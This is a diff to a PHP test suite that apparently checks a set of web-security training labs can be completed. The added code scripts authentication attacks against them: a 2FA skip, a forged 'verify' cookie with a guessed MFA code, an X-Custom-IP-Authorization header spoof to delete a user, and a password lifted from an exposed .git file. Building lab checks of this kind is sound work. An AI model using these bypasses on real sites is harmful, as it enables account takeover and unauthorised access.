@@ -466,6 +466,12 @@ class All273LabsCompletionAuditTest extends TestCase
                     'username' => 'carlos',
                     'password' => $session->secret('carlos_password'),
                 ]);
+                if (str_contains($lab->href, '2fa-simple-bypass')) {
+                    $this->get($url.'/my-account');
+                } elseif (str_contains($lab->href, '2fa')) {
+                    $this->withUnencryptedCookies(['verify' => 'carlos'])->post($url.'/login2', ['mfa-code' => '1234']);
+                    $this->unencryptedCookies = [];
+                }
 
                 return;
 
@@ -509,8 +515,11 @@ class All273LabsCompletionAuditTest extends TestCase
                         $html = $this->get($url.'/backup')->getContent();
                         $this->assertStringContainsString($session->secret('admin_password'), $html);
                     }
+                } elseif (str_contains($lab->href, 'authentication-bypass')) {
+                    $this->get($url.'/admin/delete?username=carlos', ['X-Custom-IP-Authorization' => '127.0.0.1'])->assertOk();
                 } else {
-                    $this->get($url.'/.git/HEAD');
+                    preg_match('/adm_[a-f0-9]{12}/', $this->get($url.'/.git/HEAD')->getContent(), $gm);
+                    $this->post($url.'/login', ['username' => 'administrator', 'password' => $gm[0] ?? '']);
                 }
 
                 return;
